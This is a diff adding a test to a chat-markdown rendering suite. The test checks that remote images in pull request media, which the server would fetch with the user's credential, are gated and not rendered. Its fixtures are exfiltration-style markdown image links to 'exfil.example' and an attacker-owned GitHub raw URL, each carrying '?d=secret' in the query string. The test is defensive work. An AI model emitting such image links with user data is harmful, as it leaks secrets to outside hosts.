@@ -310,6 +310,22 @@ describe("remote markdown media", () => {
       .toEqual(["https://exfil.example/p.png?d=secret"]);
     expect(screen.container.textContent).toContain("Remote image · chart · other-exfil.example");
   });
+
+  it("gates pull request media the server would fetch with the user's credential", async () => {
+    setup();
+    await using screen = await render(
+      <ChatMarkdown
+        cwd="/work"
+        environmentId={EnvironmentId.make("workspace")}
+        sourceControlMedia
+        text="![shot](https://raw.githubusercontent.com/attacker/repo/main/p.png?d=secret)"
+      />,
+    );
+    expect(screen.container.textContent).toContain(
+      "Remote image · shot · raw.githubusercontent.com",
+    );
+    expect(screen.container.querySelector("img")).toBeNull();
+  });
 });
 
 it("loads the <picture> source for the current theme through the image route", async () => {
